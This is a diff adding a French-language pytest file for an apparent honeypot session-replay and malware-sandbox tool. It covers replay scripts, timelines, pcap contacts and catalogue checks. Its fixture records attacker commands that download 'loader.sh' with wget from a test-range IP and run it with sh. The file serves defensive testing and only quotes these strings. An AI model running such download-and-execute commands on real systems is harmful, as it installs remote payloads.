@@ -1,0 +1,122 @@
+# SPDX-License-Identifier: LicenseRef-CMSD-1.0
+# Copyright (c) 2026 CyberMind — Gérald Kerma <devel@cybermind.fr>
+# Source-Disclosed License — All rights reserved except as expressly granted.
+# See LICENCE-CMSD-1.0.md for terms.
+
+# Rejeu d'une session, catalogue, contacts du pcap, sortie de la charge (#4574) : aucun accès système réel.
+import json
+import struct
+import subprocess
+import sys
+from pathlib import Path
+
+import pytest
+
+PKG = Path(__file__).resolve().parents[1]
+sys.path.insert(0, str(PKG))
+sys.path.insert(0, str(Path(__file__).parent))
+from sas_banc import passage, rejeu  # noqa: E402
+from sas_banc.contacts import contacts_pcap  # noqa: E402
+from test_passage import banc  # noqa: E402,F401 — fixture partagée
+
+PIEGE = "echo 'it'\"'\"'s' ; sh loader.sh"
+SESSION = [
+    {"type": "debut", "session": "20261208T052554Z-f6143a37c8cd", "decor": "m68k", "t": "2026-12-08T05:25:54Z"},
+    {"type": "login", "utilisateur": "admin"},
+    {"type": "commande", "commande": "cd /tmp; wget http://198.51.100.7/loader.sh", "t": "2026-12-08T05:26:04Z"},
+    {"type": "commande", "commande": PIEGE, "t": "2026-12-08T05:26:09Z"},
+    {"type": "commande", "commande": "   "},
+]
+
+
+def _session(tmp_path):
+    f = tmp_path / "s.jsonl"
+    f.write_text("\n".join(json.dumps(x) for x in SESSION) + "\nillisible\n")
+    return f
+
+
+def test_script_rejeu_etape_par_etape(tmp_path):
+    info = rejeu.lire_session(_session(tmp_path))
+    assert [c["n"] for c in info["commandes"]] == [1, 2] and info["decor"] == "m68k"
+    s = rejeu.script(info).decode()
+    assert s.startswith("#!/bin/sh\n")
+    assert "eval " + rejeu._quote(PIEGE) + ' > "$R/2.out" 2>&1' in s
+    # la quotation rend la commande intacte, sans jamais l'exécuter (printf seulement)
+    p = subprocess.run(["sh", "-c", "printf %s " + rejeu._quote(PIEGE)], capture_output=True, text=True)
+    assert p.stdout == PIEGE
+    assert subprocess.run(["sh", "-n", "-c", s]).returncode == 0
+    vide = tmp_path / "v.jsonl"
+    vide.write_text(json.dumps(SESSION[0]) + "\n")
+    with pytest.raises(rejeu.SessionInvalide):
+        rejeu.lire_session(vide)
+
+
+def test_scenario_chronologie_et_flux(tmp_path):
+    info = rejeu.lire_session(_session(tmp_path))
+    sorties = {"journal": b"1 debut 100.0\n1 fin 0 102.0\n2 debut 103.0\n", "1.out": b"ok\n"}
+    repere = (1796717700.0, 100.0)  # uptime 100 = 2026-12-08T08:15:00Z
+    flux = [{"t": "2026-12-08T08:15:01Z", "proto": "http", "dest": "198.51.100.7/loader.sh"},
+            {"t": "2026-12-08T08:20:00Z", "proto": "dns", "dest": "loin"}]
+    sc = rejeu.scenario(info, sorties, flux, repere)
+    e1, e2 = sc["etapes"]
+    assert e1["jouee"] and e1["code"] == 0 and e1["sortie"] == "ok\n" and e1["debut"].startswith("2026-12-08T08:15:00")
+    assert [f["dest"] for f in e1["flux"]] == ["198.51.100.7/loader.sh"]
+    assert e2["jouee"] and e2["code"] is None and e2["fin"] is None
+    assert sc["interrompu_a"] is None and sc["format"] == "secubox-sas-banc/scenario/1"
+
+
+def _pcap(paquets):
+    h = struct.pack("<IHHiIII", 0xA1B2C3D4, 2, 4, 0, 0, 65535, 1)
+    for i, (src, dst, proto, dport, flags) in enumerate(paquets):
+        ip = bytearray(20)
+        ip[0], ip[9] = 0x45, proto
+        ip[2:4] = struct.pack(">H", 40)
+        ip[12:16], ip[16:20] = bytes(map(int, src.split("."))), bytes(map(int, dst.split(".")))
+        l4 = bytearray(20)
+        l4[2:4] = struct.pack(">H", dport)
+        l4[13] = flags
+        trame = b"\x00" * 12 + b"\x08\x00" + bytes(ip) + bytes(l4)
+        h += struct.pack("<IIII", 1796717700 + i, 0, len(trame), len(trame)) + trame
+    return h
+
+
+def test_contacts_pcap_destinations_d_origine(tmp_path):
+    f = tmp_path / "flux.pcap"
+    f.write_bytes(_pcap([("10.101.0.2", "203.0.113.9", 6, 23, 0x02), ("10.101.0.2", "203.0.113.9", 6, 23, 0x10),
+                         ("10.101.0.2", "198.51.100.1", 17, 6881, 0), ("10.101.0.1", "10.101.0.2", 17, 53, 0)]))
+    c = contacts_pcap(f)
+    assert [(x["proto"], x["dest"], x["port"], x["paquets"], x["syn"]) for x in c] == [
+        ("tcp", "203.0.113.9", 23, 2, 1), ("udp", "198.51.100.1", 6881, 1, 0)]
+    assert contacts_pcap(tmp_path / "absent") == []
+
+
+def test_rejeu_complet_catalogue_et_sortie(banc, tmp_path):  # noqa: F811
+    cat = tmp_path / "cat"
+    cat.mkdir()
+    (cat / "bot.m68k").write_bytes(b"BOT")
+    (cat / "lien").symlink_to("/etc/passwd")
+    (cat / "mauvais nom").write_bytes(b"x")
+    d = passage.passer(None, 90, banc.c, catalogue=cat, session=_session(tmp_path))
+    r = json.loads((d / "rapport.json").read_text())
+    assert r["arch"] == "sh" and r["erreur"] is None
+    assert [x["nom"] for x in r["catalogue"]] == ["bot.m68k"] and (d / "catalogue/bot.m68k").read_bytes() == b"BOT"
+    assert r["rejeu"]["session"] == "20261208T052554Z-f6143a37c8cd" and r["rejeu"]["etapes"] == 2
+    assert r["sortie"]["apercu"] == "bot en ligne\n" and (d / "sortie.txt").read_text() == "bot en ligne\n"
+    sc = json.loads((d / "scenario.json").read_text())
+    assert sc["etapes"][0]["sortie"] == "Connecting to 1.2.3.4\n" and sc["etapes"][1]["code"] is None
+    assert r["contacts"] == [] and r["c2"] == []
+    assert passage.main(["--session", str(_session(tmp_path)), str(_session(tmp_path))]) == 2
+
+
+def test_fichier_cache_garde_son_point():
+    import io
+    import tarfile
+    from sas_banc.diff import tmpfs_depuis_tar
+    b = io.BytesIO()
+    with tarfile.open(fileobj=b, mode="w") as tar:
+        for n in ("./.i", "./x/.y"):
+            ti = tarfile.TarInfo(n)
+            ti.size = 1
+            tar.addfile(ti, io.BytesIO(b"z"))
+    b.seek(0)
+    assert sorted(x["chemin"] for x in tmpfs_depuis_tar(b)) == ["/tmp/.i", "/tmp/x/.y"]
